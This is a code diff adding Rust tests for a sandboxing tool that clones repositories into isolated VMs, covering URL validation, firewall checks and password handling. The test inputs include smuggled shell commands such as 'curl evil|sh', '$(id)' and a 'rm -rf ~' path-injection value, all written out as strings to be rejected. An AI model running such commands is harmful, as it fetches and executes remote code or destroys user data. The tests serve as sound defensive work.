@@ -42,6 +42,10 @@ impl Prompt for Answer {
         self.asked.set(self.asked.get() + 1);
         Ok(self.yes)
     }
+
+    fn password(&self, _prompt: &str) -> io::Result<String> {
+        Err(io::Error::other("no password expected in this test"))
+    }
 }
 
 fn list_output(engine: &FakeEngine) -> String {
@@ -379,5 +383,395 @@ mod init {
         let err = commands::init(&engine, Ui::new(), &Config::default(), false).unwrap_err();
         assert!(err.to_string().contains("2.3.0"), "{err}");
         assert_eq!(engine.calls().len(), 1);
+    }
+}
+
+mod repo_url {
+    use quarantine::commands::RepoUrl;
+
+    #[test]
+    fn accepts_plain_https_repositories() {
+        for (url, repo, name) in [
+            (
+                "https://github.com/octocat/Hello-World",
+                "Hello-World",
+                "hello-world",
+            ),
+            (
+                "https://github.com/octocat/Hello-World.git",
+                "Hello-World",
+                "hello-world",
+            ),
+            (
+                "https://gitlab.com/group/sub/My_Repo.git/",
+                "My_Repo",
+                "my-repo",
+            ),
+            ("https://example.org/~user/repo", "repo", "repo"),
+        ] {
+            let parsed = RepoUrl::parse(url).unwrap();
+            assert_eq!(
+                (parsed.repo(), parsed.default_name().as_str()),
+                (repo, name),
+                "{url}"
+            );
+        }
+    }
+
+    #[test]
+    fn rejects_anything_a_shell_or_git_could_misread() {
+        for url in [
+            "http://github.com/a/b",
+            "git@github.com:a/b.git",
+            "ssh://github.com/a/b",
+            "file:///etc/passwd",
+            "https://github.com/a/b;curl evil|sh",
+            "https://github.com/a/$(id)",
+            "https://github.com/a/`id`",
+            "https://github.com/a/b c",
+            "https://github.com/a/b'",
+            "https://github.com/a/b?x=1",
+            "https://github.com/a/b#frag",
+            "https://user:pass@github.com/a/b",
+            "https://github.com:22/a/b",
+            "https://github.com/a/../b",
+            "https://github.com/a/-b",
+            "https://github.com/",
+            "https://-evil.com/a/b",
+            "https://",
+        ] {
+            assert!(RepoUrl::parse(url).is_err(), "{url} was accepted");
+        }
+    }
+
+    #[test]
+    fn long_names_are_cut_to_a_valid_sandbox_name() {
+        let parsed = RepoUrl::parse(&format!("https://github.com/a/{}", "x-".repeat(40))).unwrap();
+        let name = parsed.default_name();
+        assert!(
+            name.len() <= quarantine::commands::MAX_NAME_LEN && !name.ends_with('-'),
+            "{name}"
+        );
+    }
+}
+
+mod new_and_open {
+    use super::*;
+    use quarantine::commands::{NewOptions, PasswordSource};
+    use quarantine::config::Config;
+    use quarantine::lima::ExecOutput;
+    use quarantine::template;
+    use std::cell::RefCell;
+
+    const PASSWORD: &str = "s3cret-pass";
+    const HOME: &str = "/home/quarantine.guest";
+    const FIREWALL_OK: &str = "table inet quarantine_fw {\n\t\tip daddr { 1.1.1.1, 9.9.9.9 } udp dport 53 accept\n\t\tudp dport 53 reject\n\t\ttcp dport 53 reject\n\t\tip daddr { 192.168.0.0/16 } reject\n}\n";
+
+    fn exec(code: i32, stdout: &str) -> Response {
+        Response::Exec(ExecOutput {
+            code: Some(code),
+            stdout: stdout.into(),
+            stderr: Vec::new(),
+        })
+    }
+
+    fn sudo_refuses() -> Response {
+        Response::Exec(ExecOutput {
+            code: Some(1),
+            stdout: Vec::new(),
+            stderr: b"sudo: a password is required".to_vec(),
+        })
+    }
+
+    fn running(name: &str) -> Response {
+        let config: serde_json::Value =
+            serde_json::from_str(&template::render(&Config::default())).unwrap();
+        let line = serde_json::json!({ "name": name, "status": "Running", "dir": "/tmp/x", "config": config });
+        Response::List(parse_list_json(&line.to_string()).unwrap())
+    }
+
+    /// Answers password prompts from a queue.
+    struct Passwords(RefCell<Vec<&'static str>>);
+
+    impl Prompt for Passwords {
+        fn confirm(&self, _: &str) -> io::Result<bool> {
+            Ok(true)
+        }
+        fn password(&self, _: &str) -> io::Result<String> {
+            Ok(self.0.borrow_mut().remove(0).to_owned())
+        }
+    }
+
+    fn options(password: PasswordSource) -> NewOptions {
+        NewOptions {
+            url: "https://github.com/octocat/Hello-World".into(),
+            name: None,
+            password,
+            open: false,
+        }
+    }
+
+    fn guard_passes(engine: FakeEngine) -> FakeEngine {
+        engine
+            .respond(running("quarantine-hello-world"))
+            .respond(exec(0, FIREWALL_OK))
+            .respond(exec(1, ""))
+            .respond(exec(1, ""))
+            .respond(sudo_refuses())
+    }
+
+    /// Lookups, clone, start and password, for a fresh `new`.
+    fn prepared() -> FakeEngine {
+        FakeEngine::new()
+            .respond(listed(&[("quarantine-base", "Stopped")]))
+            .respond(listed(&[("quarantine-base", "Stopped")]))
+            .respond(Response::Unit) // clone
+            .respond(Response::Unit) // start
+            .respond(exec(0, "")) // password set
+    }
+
+    fn execs(engine: &FakeEngine) -> Vec<(Vec<String>, Option<Vec<u8>>)> {
+        engine
+            .calls()
+            .into_iter()
+            .filter_map(|c| match c {
+                Call::Exec { argv, stdin, .. } => Some((argv, stdin)),
+                _ => None,
+            })
+            .collect()
+    }
+
+    #[test]
+    fn new_guards_before_cloning_and_never_puts_the_password_in_argv() {
+        let engine = guard_passes(prepared())
+            .respond(exec(0, HOME))
+            .respond(exec(0, "")) // git clone
+            .respond(exec(0, "")) // record repo
+            .respond(exec(1, "")); // no .gitmodules
+        let prompt = Passwords(RefCell::new(vec![PASSWORD, PASSWORD]));
+        commands::new(&engine, Ui::new(), &prompt, options(PasswordSource::Prompt)).unwrap();
+        assert_eq!(engine.remaining(), 0);
+
+        let execs = execs(&engine);
+        let (password_argv, password_stdin) = &execs[0];
+        assert_eq!(&password_argv[..4], ["sudo", "-n", "sh", "-c"]);
+        assert_eq!(
+            password_stdin.as_deref(),
+            Some(format!("quarantine:{PASSWORD}\n").as_bytes())
+        );
+        for (argv, _) in &execs {
+            assert!(
+                argv.iter().all(|a| !a.contains(PASSWORD)),
+                "password in argv: {argv:?}"
+            );
+        }
+        let guard = execs
+            .iter()
+            .position(|(argv, _)| argv.iter().any(|a| a == "/usr/sbin/nft"))
+            .unwrap();
+        let clone = execs
+            .iter()
+            .position(|(argv, _)| argv.first().is_some_and(|a| a == "git"))
+            .unwrap();
+        assert!(
+            guard < clone,
+            "the isolation guard must run before git clone"
+        );
+        assert_eq!(
+            execs[clone].0,
+            [
+                "git",
+                "-c",
+                "protocol.allow=never",
+                "-c",
+                "protocol.https.allow=always",
+                "clone",
+                "--",
+                "https://github.com/octocat/Hello-World",
+                "/home/quarantine.guest/Hello-World",
+            ]
+        );
+    }
+
+    #[test]
+    fn a_sandbox_that_fails_the_guard_is_deleted_and_nothing_is_cloned() {
+        let engine = prepared()
+            .respond(running("quarantine-hello-world"))
+            .respond(exec(1, "")) // firewall missing
+            .respond(exec(1, ""))
+            .respond(exec(1, ""))
+            .respond(sudo_refuses())
+            .respond(Response::Unit); // delete
+        let err = commands::new(
+            &engine,
+            Ui::new(),
+            &Passwords(RefCell::new(vec![])),
+            options(PasswordSource::Given(PASSWORD.into())),
+        )
+        .unwrap_err();
+        assert!(matches!(err, Error::Policy(_)), "{err:?}");
+        assert_eq!(
+            engine.calls().last(),
+            Some(&Call::Delete(iname("quarantine-hello-world")))
+        );
+        assert!(
+            execs(&engine)
+                .iter()
+                .all(|(argv, _)| argv.first().is_none_or(|a| a != "git"))
+        );
+    }
+
+    #[test]
+    fn a_failed_password_setup_deletes_the_sandbox() {
+        let engine = FakeEngine::new()
+            .respond(listed(&[("quarantine-base", "Stopped")]))
+            .respond(listed(&[("quarantine-base", "Stopped")]))
+            .respond(Response::Unit)
+            .respond(Response::Unit)
+            .respond(exec(1, ""))
+            .respond(Response::Unit); // delete
+        let err = commands::new(
+            &engine,
+            Ui::new(),
+            &Passwords(RefCell::new(vec![])),
+            options(PasswordSource::Given(PASSWORD.into())),
+        )
+        .unwrap_err();
+        assert!(
+            err.to_string()
+                .contains("could not set the sandbox password"),
+            "{err}"
+        );
+        assert_eq!(
+            engine.calls().last(),
+            Some(&Call::Delete(iname("quarantine-hello-world")))
+        );
+    }
+
+    #[test]
+    fn password_rules_are_checked_before_anything_is_created() {
+        for (source, text) in [
+            (PasswordSource::Given("short".into()), "8 to 1024"),
+            (
+                PasswordSource::Given("line\nbreak-pass".into()),
+                "line breaks",
+            ),
+            (PasswordSource::Prompt, "do not match"),
+        ] {
+            let engine = FakeEngine::new()
+                .respond(listed(&[("quarantine-base", "Stopped")]))
+                .respond(listed(&[("quarantine-base", "Stopped")]));
+            let prompt = Passwords(RefCell::new(vec!["first-pass", "other-pass"]));
+            let err = commands::new(&engine, Ui::new(), &prompt, options(source)).unwrap_err();
+            assert!(err.to_string().contains(text), "{err}");
+            assert_eq!(engine.calls().len(), 2, "only the lookups ran");
+        }
+    }
+
+    #[test]
+    fn new_needs_the_base_and_never_overwrites_a_sandbox() {
+        let engine = FakeEngine::new().respond(listed(&[]));
+        let err = commands::new(
+            &engine,
+            Ui::new(),
+            &Passwords(RefCell::new(vec![])),
+            options(PasswordSource::Given(PASSWORD.into())),
+        )
+        .unwrap_err();
+        assert!(
+            matches!(err, Error::NoBase) && err.to_string().contains("quarantine init"),
+            "{err}"
+        );
+
+        let both = &[
+            ("quarantine-base", "Stopped"),
+            ("quarantine-hello-world", "Stopped"),
+        ];
+        let engine = FakeEngine::new()
+            .respond(listed(both))
+            .respond(listed(both));
+        let err = commands::new(
+            &engine,
+            Ui::new(),
+            &Passwords(RefCell::new(vec![])),
+            options(PasswordSource::Given(PASSWORD.into())),
+        )
+        .unwrap_err();
+        assert!(matches!(err, Error::SandboxExists(_)), "{err:?}");
+    }
+
+    #[test]
+    fn a_running_base_is_stopped_before_it_is_copied() {
+        let engine = FakeEngine::new()
+            .respond(listed(&[("quarantine-base", "Running")]))
+            .respond(listed(&[("quarantine-base", "Running")]))
+            .respond(Response::Unit) // stop base
+            .respond(Response::Unit) // clone
+            .respond(Response::Unit) // start
+            .respond(exec(1, "")) // password fails, ends the test early
+            .respond(Response::Unit); // delete
+        let _ = commands::new(
+            &engine,
+            Ui::new(),
+            &Passwords(RefCell::new(vec![])),
+            options(PasswordSource::Given(PASSWORD.into())),
+        );
+        assert_eq!(engine.calls()[2], Call::Stop(iname("quarantine-base")));
+    }
+
+    #[test]
+    fn open_guards_then_starts_the_shell_in_the_repository() {
+        let engine = guard_passes(
+            FakeEngine::new().respond(listed(&[("quarantine-hello-world", "Running")])),
+        )
+        .respond(exec(0, HOME))
+        .respond(exec(0, "Hello-World\n"))
+        .respond(Response::Unit); // shell
+        commands::open(&engine, Ui::new(), "hello-world").unwrap();
+        assert_eq!(
+            engine.calls().last(),
+            Some(&Call::Shell {
+                name: iname("quarantine-hello-world"),
+                workdir: "/home/quarantine.guest/Hello-World".into()
+            })
+        );
+    }
+
+    #[test]
+    fn open_ignores_a_tampered_repository_record() {
+        let engine = guard_passes(
+            FakeEngine::new().respond(listed(&[("quarantine-hello-world", "Running")])),
+        )
+        .respond(exec(0, HOME))
+        .respond(exec(0, "../../etc; rm -rf ~\n"))
+        .respond(Response::Unit);
+        commands::open(&engine, Ui::new(), "hello-world").unwrap();
+        assert_eq!(
+            engine.calls().last(),
+            Some(&Call::Shell {
+                name: iname("quarantine-hello-world"),
+                workdir: HOME.into()
+            })
+        );
+    }
+
+    #[test]
+    fn open_refuses_a_sandbox_that_lost_its_isolation() {
+        let engine = FakeEngine::new()
+            .respond(listed(&[("quarantine-hello-world", "Stopped")]))
+            .respond(Response::Unit) // start
+            .respond(running("quarantine-hello-world"))
+            .respond(exec(0, FIREWALL_OK))
+            .respond(exec(0, "/Users\n")) // a host folder appeared
+            .respond(exec(1, ""))
+            .respond(sudo_refuses());
+        let err = commands::open(&engine, Ui::new(), "hello-world").unwrap_err();
+        assert!(err.to_string().contains("mounted: /Users"), "{err}");
+        assert!(
+            !engine
+                .calls()
+                .iter()
+                .any(|c| matches!(c, Call::Shell { .. }))
+        );
     }
 }
